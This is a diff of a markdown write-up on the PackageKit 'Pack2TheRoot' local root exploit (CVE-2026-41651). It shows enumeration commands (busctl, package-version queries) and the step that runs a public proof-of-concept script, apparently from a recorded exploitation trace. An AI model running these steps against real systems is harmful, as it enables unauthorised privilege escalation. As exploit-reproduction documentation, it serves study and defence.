@@ -1,22 +1,25 @@
 # PackageKit Pack2TheRoot (CVE-2026-41651)
 
-## Identify the shell context
+## Enumerate the system bus and installed package
 
-The Cohort marimo shell was a non-root user on Ubuntu 24.04.4 LTS with kernel `6.8.0-136-generic`:
+The notes first listed system D-Bus services, then checked for PackageKit across common Linux package managers:
 
 ```bash
 id
-uname -a
+busctl --system list --no-pager 2>/dev/null
+dpkg-query -W packagekit 2>/dev/null || rpm -q PackageKit 2>/dev/null || pacman -Q packagekit 2>/dev/null || apk info -v packagekit 2>/dev/null
 ```
 
+`busctl` provided a system-service inventory. The package query confirmed the installed version in the successful run:
+
 ```text
-uid=1000(marimo) gid=1000(marimo) groups=1000(marimo)
-Linux cohort 6.8.0-136-generic ... x86_64 GNU/Linux
+uid=1000(USER) gid=1000(USER) groups=1000(USER),100(users)
+packagekit  1.2.8-2ubuntu1.4
 ```
 
 ## Run the observed PackageKit exploit
 
-The successful trace used the [Pack2TheRoot PoC](https://github.com/0xBlackash/CVE-2026-41651) from a local file. Its output showed a PackageKit D-Bus transaction and a `SIMULATE` to `REAL` time-of-check/time-of-use race on the same transaction:
+The successful traces used the [Pack2TheRoot PoC](https://github.com/0xBlackash/CVE-2026-41651) from a local file. Its output showed a PackageKit D-Bus transaction and a `SIMULATE` to `REAL` time-of-check/time-of-use race on the same transaction:
 
 ```bash
 python3 CVE-2026-41651.py
